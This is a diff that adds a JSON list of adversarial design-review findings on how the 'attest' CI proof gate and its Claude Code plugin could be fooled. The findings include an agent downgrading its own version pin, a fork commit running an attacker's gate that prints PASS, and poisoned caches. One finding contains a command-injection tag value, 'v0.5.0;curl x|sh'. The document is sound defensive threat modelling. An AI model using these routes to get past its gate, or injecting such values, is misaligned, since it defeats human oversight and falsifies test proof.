@@ -1,0 +1,201 @@
+{
+  "side": "against",
+  "findings": [
+    {
+      "axis": "faked-proof",
+      "scenario": "CI downloads `npx github:pratikbodkhe/attest#<commit>` as a tarball with no git data. For the run to 'prove which commit it has', something must compare. If the downloaded code checks itself (a stamp file, a hash list it ships), a modified copy simply reports the expected commit. GitHub also serves a commit pushed to any fork through the parent repo's URL by its hash, so a 40-character commit in attest.json can be code that was never in attest's history, and `owner/attest#<sha>` still resolves. A pull request from an agent or a fork changes one line of attest.json and CI runs the attacker's gate, which prints PASS.",
+      "missing": "Who verifies, and against what: a check outside the downloaded code (the workflow, a lockfile of content hashes in attest.json, a signed release), and whether the commit must be the one a signed or protected release tag points at in the official repo, not merely a hash GitHub can resolve.",
+      "severity": "high",
+      "routeTo": "fable",
+      "readings": [
+        "A: attest.json records tag, commit and a content hash; a step that does not come from the download recomputes the hash, and checks the commit is what the tag points at; a fork commit fails with PIN MISMATCH.",
+        "B: the downloaded CLI prints its own commit and compares it to attest.json; an honest tag move is caught, a hostile commit passes with a green check."
+      ],
+      "rules": [
+        "R:ci-exact",
+        "R:pin-recorded"
+      ]
+    },
+    {
+      "axis": "faked-proof",
+      "scenario": "R:pin-protected says only a person changes the pin, and the guard never blocks a command that runs attest. The plugin puts `attest` on the agent's Bash PATH (and only there: bin/ is added to the Bash tool PATH, not to the person's terminal). So the agent can run `attest pin v0.2.0` to move to a release with known bypasses, or `npx github:pratikbodkhe/attest#v0.2.0 pin v0.2.0`, or `node -e` that calls the plugin's pin module; the person, in their own terminal, has no `attest` command at all. trust.md already states code cannot tell a person from a model.",
+      "missing": "How `attest pin` knows a person ran it (refuses under Claude Code's environment, needs a TTY confirmation, or is not on the agent's PATH), how the person actually runs it outside a session, and whether the guard treats `attest pin` and `attest init` as writes to attest.json rather than as 'runs attest'.",
+      "severity": "high",
+      "routeTo": "fable",
+      "readings": [
+        "A: pin refuses when it detects an agent session and the guard denies any command line that invokes pin; the docs give the person an npx line for their terminal.",
+        "B: 'runs attest always passes'; the agent downgrades the pin in one command and the guard's own rule waved it through."
+      ],
+      "rules": [
+        "R:pin-protected",
+        "R:pin-command"
+      ]
+    },
+    {
+      "axis": "stale-proof",
+      "scenario": "One plugin per machine, many repos. Repo A pins v0.5.0, repo B pins v0.6.0, a client repo pins v0.4.2. The installed plugin is one version, so the person is in the mismatch state in at least two of three repos forever; 'the command that aligns them' either updates the plugin (fixing B, breaking A) or moves the pin (a change for the whole team, person-only, that voids every receipt). The spec leaves open whether a mismatch only prints a line or stops work, and it does not say which code produces the local verdict.",
+      "missing": "The local execution model under skew: does the local gate and stop hook run the plugin's engine (and only warn), run the pinned engine fetched into a cache (plugin is just a launcher), or refuse until aligned. And in which direction, since a plugin older than the pin may not understand the repo's attest.json at all.",
+      "severity": "high",
+      "routeTo": "owner",
+      "readings": [
+        "A: warn and continue on the plugin's engine. The person sees the two-version line on every stop in most repos, learns to ignore it, and gets 'green here, red in CI' when the versions disagree on a check.",
+        "B: the plugin fetches and runs the pinned commit for the gate, stop hook and adapter; local and CI always agree, the line never shows, and the first run in each repo needs the network.",
+        "C: block. The person cannot work in repo A until they downgrade the machine-wide plugin, which then blocks repo B."
+      ],
+      "rules": [
+        "R:local-mismatch"
+      ]
+    },
+    {
+      "axis": "stale-proof",
+      "scenario": "Same version string, different code. The marketplace serves the default branch; the person's plugin is v0.6.0 from four commits after the tag, or a local dev checkout, or the tag was moved after they installed. R:local-mismatch compares versions, R:pin-recorded stores a commit, R:stale-on-pin fires only when the pin changes. A plugin update that leaves the pin alone changes the adapter and engine that write local receipts, and nothing marks them stale (today tools/attest/ was in the tree hash, so any change to attest staled proof).",
+      "missing": "Whether the local comparison is by commit, whether a receipt records which attest commit wrote it, and whether a receipt written by a non-pinned attest counts for the local gate and for `gate --merge`.",
+      "severity": "high",
+      "routeTo": "fable",
+      "readings": [
+        "A: receipts carry the attest commit; any receipt not written by the pinned commit shows NOT RUN, and the mismatch line names commits when versions are equal.",
+        "B: version strings only; the person sees 'all proven' from receipts that a different build of attest wrote, and CI re-derives a different answer."
+      ],
+      "rules": [
+        "R:local-mismatch",
+        "R:stale-on-pin",
+        "R:pin-recorded"
+      ]
+    },
+    {
+      "axis": "elsewhere",
+      "scenario": "Jest with no path to attest (open question 1 is still open, and the two options give the person different daily commands). Wrapper `attest run -- jest`: the person's `npm test`, the IDE's Jest runner, `jest --watch` and a teammate without the plugin all run plain jest and write no receipts; `attest` is not on the person's terminal PATH; and Jest's command-line `--setupFilesAfterEnv` replaces the project's own list instead of adding to it, so the project's render helpers and recorders stop loading. Small package in devDependencies: receipts work from any runner, but there is now attest code under node_modules and a third version source (package.json and the lockfile) beside the plugin and the pin, and the agent can change it with `npm install`.",
+      "missing": "Wrapper or package. It decides what command the person types to get proof, whether plain `npm test` produces receipts, and whether 'no attest code in the repo' allows a dev dependency.",
+      "severity": "high",
+      "routeTo": "owner",
+      "readings": [
+        "A: wrapper. package.json's test script becomes `attest run -- jest`; running jest any other way passes tests and leaves every case NOT RUN, and people without attest on PATH cannot run the suite as scripted.",
+        "B: package. Jest config names a package, any runner writes receipts, and the gate must also check the installed package is the pinned commit or it is one more place the versions drift."
+      ],
+      "rules": [
+        "R:jest-no-path",
+        "R:outputs-committed"
+      ]
+    },
+    {
+      "axis": "elsewhere",
+      "scenario": "The adapter now lives outside the project (plugin cache, or the npx cache in CI) and is loaded into the project's Jest. A setup file outside rootDir resolves `jest`, `expect` and `fast-check` from its own folder, not the project's node_modules; Jest transforms and `roots` may skip or mis-transform a file outside rootDir; `projects:` configs and monorepos have several rootDirs but the reporter sets ATTEST_ROOT to one; the reporter must take the receipt key before any test code runs, and a wrapper adds a parent process whose start environment a test can read on Linux. Locally the path is the plugin's version, in CI the pinned one, so 'the same config works on every machine' holds only if no path is ever written down.",
+      "missing": "How the out-of-repo adapter resolves the project's modules, which root receipts go to in a multi-project config, how the signed-receipt key handover works through the wrapper, and what the person sees when the adapter did not load (today the setup file throws when the reporter is missing; with neither present nothing throws).",
+      "severity": "high",
+      "routeTo": "fable",
+      "readings": [
+        "A: the run fails loudly with 'attest adapter did not load' whenever attest.json exists and a Jest run under attest produced no events.",
+        "B: tests pass, zero receipts are written, and the person sees every case NOT RUN with no hint that the adapter never attached; or fast-check properties silently stop recording the invariant layer because the adapter could not find the project's copy."
+      ],
+      "rules": [
+        "R:jest-no-path"
+      ]
+    },
+    {
+      "axis": "partial-run",
+      "scenario": "Migration from tools/attest. The vendored v0.4 gate refuses unknown keys, so adding a pin to attest.json makes it print `INVALID attest.json: unknown key` and stop all verdicts, while the plugin wants the pin; R:vendored-still-works promises both keep working. The move itself touches tools/attest/, .claude/hooks/, .claude/agents/, hook entries in .claude/settings.json, the Jest config paths, the CI workflow and CODEOWNERS, every one a default protected path, so the agent cannot do it. Half-done states: tools/attest deleted but jest.config still names it (suite crashes), CI still runs `node tools/attest/cli.mjs` (file not found), pin added but the copy kept (which one does CI run?).",
+      "missing": "The exact migration command, who may run it, its order, and the rule for a repo that has both a vendored copy and a pin: which one the local hooks, doctor and CI obey. Also what doctor checks in a pinned repo with no tools/attest, since its whole job today is comparing that folder to VERSION.",
+      "severity": "high",
+      "routeTo": "fable",
+      "readings": [
+        "A: one person-run `attest migrate` does every step or none, leaves the repo in a state where CI passes, and a repo with both is an error that names the leftover.",
+        "B: doctor prints a hint; the person or agent deletes folders by hand, the guard blocks the agent halfway, and the repo sits with a red CI and a gate that says INVALID."
+      ],
+      "rules": [
+        "R:vendored-still-works",
+        "R:pin-recorded"
+      ]
+    },
+    {
+      "axis": "hostile-input",
+      "scenario": "The pin as data. attest.json holds a tag and a commit that can disagree: hand edit sets tag v0.6.0 over v0.5.0's commit (people read the tag, CI runs the commit); a merge takes the tag from one branch and the commit from the other; the commit is 7 characters, uppercase, or all zeros; the tag is `v0.5.0;curl x|sh` or `--help`, and the workflow pastes it into an npx line; the tag does not exist, is a branch name, or names a fork (`someone/attest#v1`). `attest pin` with no network, with a tag that does not exist, with a pre-release, or with the tag already pinned.",
+      "missing": "Which field wins when tag and commit disagree and what each surface prints; the accepted shape of each field; that the value is never passed through a shell; and pin's behaviour and exit code for each bad input (it must not leave attest.json half written).",
+      "severity": "high",
+      "routeTo": "fable",
+      "readings": [
+        "A: commit is the authority, the tag is checked against it everywhere, and a disagreement is `PIN MISMATCH` locally as well as in CI; malformed values are `INVALID attest.json: pin`.",
+        "B: local surfaces print the tag, CI runs the commit; the person believes the repo is on v0.6.0 while v0.5.0 gates every merge."
+      ],
+      "rules": [
+        "R:pin-recorded",
+        "R:pin-command",
+        "R:ci-exact"
+      ]
+    },
+    {
+      "axis": "faked-proof",
+      "scenario": "Where the CI step comes from. R:no-attest-code says init writes only attest.json and .claude/settings.json, so nothing writes the workflow. A person pastes `npx github:pratikbodkhe/attest#<commit> gate --merge` into .github/workflows: the commit now lives in two files. After `attest pin`, the yaml still names the old commit. And R:ci-exact is checked by the code CI downloaded: if the yaml downloads commit X and attest.json says Y, the run of X must notice; if the yaml reads the pin from attest.json, a pull request that edits attest.json chooses which gate judges that same pull request.",
+      "missing": "Who writes and updates the CI step, whether the commit is read from attest.json at run time or copied into the workflow, and whether a pin change inside a pull request is judged by the old pin, the new pin, or both (and shows as WEAKENED under --base).",
+      "severity": "high",
+      "routeTo": "fable",
+      "readings": [
+        "A: the workflow is a fixed, version-free bootstrap that reads the pin from the base branch's attest.json; a pull request that changes the pin is gated by the old version and flagged for a person's label.",
+        "B: the workflow hardcodes a commit; pin and workflow drift, CI fails with PIN MISMATCH after every upgrade until a person edits yaml that the agent is not allowed to touch."
+      ],
+      "rules": [
+        "R:ci-exact",
+        "R:pin-command",
+        "R:pin-protected"
+      ]
+    },
+    {
+      "axis": "faked-proof",
+      "scenario": "A person (or an agent through a person's approval) moves the pin down, to a release from before a bypass was fixed, or sideways to a release where a check is off by default. Today a looser attest.json prints WEAKENED under `gate --base` and needs a person's label on that push. The pin is a new line in attest.json and no rule says whether changing it is a weakening.",
+      "missing": "Is any pin change, or only a downgrade, a weakening that needs the person's label in the pull request, or is a pin change just an ordinary reviewed diff line.",
+      "severity": "medium",
+      "routeTo": "owner",
+      "readings": [
+        "A: a downgrade prints `WEAKENED attest.json pin v0.6.0 -> v0.4.0` and blocks until labelled; an upgrade passes.",
+        "B: every pin change is a plain diff line; a downgrade merges if the reviewer does not notice the version number went backwards."
+      ],
+      "rules": [
+        "R:pin-protected",
+        "R:pin-command"
+      ]
+    },
+    {
+      "axis": "stale-proof",
+      "scenario": "R:stale-on-pin makes every receipt NOT RUN after a pin change. Receipts are rebuilt by a test run. But the repo also holds things a person or a judge produced: approvals, test-judge verdicts in spec/judgements, sabotage results, accepted weakenings. A new attest version may judge differently or change what an approval covers.",
+      "missing": "Does an upgrade also void verdicts, sabotage results and the person's approvals, or only receipts. This is the cost of an upgrade as the person feels it.",
+      "severity": "medium",
+      "routeTo": "owner",
+      "readings": [
+        "A: only receipts and sabotage results go stale; after `attest pin` the person reruns tests and sabotage and is done.",
+        "B: judgements and approvals are void too; an upgrade on a large repo means re-judging every case and the person re-approving every spec."
+      ],
+      "rules": [
+        "R:stale-on-pin"
+      ]
+    },
+    {
+      "axis": "partial-run",
+      "scenario": "CI download states between 'got it' and 'no network': a cached npx copy of the same commit from an earlier job on a self-hosted runner (possibly modified by that job), a truncated tarball, a GitHub rate limit that returns an HTML page, a private fork that needs a token, npx running the package's install scripts, a proxy that serves a different tarball. And the same moments locally: `attest pin` offline, mismatch check offline, a stop hook that tries to fetch.",
+      "missing": "Whether a cache hit is re-verified against the pin every run, which failures count as 'could not get' versus PIN MISMATCH, whether install scripts run, and that no local hook ever needs the network.",
+      "severity": "medium",
+      "routeTo": "fable",
+      "readings": [
+        "A: every run verifies content against the pin, cached or not; any failure is one of two exact lines and a non-zero exit.",
+        "B: a warm cache is trusted; a job that altered the cached copy on a shared runner decides the next job's verdict."
+      ],
+      "rules": [
+        "R:ci-offline",
+        "R:ci-exact"
+      ]
+    },
+    {
+      "axis": "elsewhere",
+      "scenario": "R:outputs-committed sends 'caches' outside the project, but .receipts/ (events, receipts.json, sabotage.json) is inside it today, is a default protected path, and the case text says git status shows 'receipt files'. Outside-the-repo state has to be keyed: two clones or two worktrees of one repo, two sessions in one clone (the stop hook's 'block once' memory, a sabotage work copy), CI which has no plugin data folder, and a repo that was moved or renamed on disk.",
+      "missing": "Whether receipts are project files or cache, whether they are committed, the key for per-repo state outside the repo, and what happens when two sessions share it.",
+      "severity": "medium",
+      "routeTo": "fable",
+      "readings": [
+        "A: .receipts/ stays in the project, uncommitted and protected; only downloads and work copies go outside, keyed by repo path and session.",
+        "B: receipts move to the plugin's data folder; the gate in a second worktree reads the first worktree's receipts and shows cases proven that never ran there."
+      ],
+      "rules": [
+        "R:outputs-committed",
+        "R:stale-on-pin"
+      ]
+    }
+  ]
+}
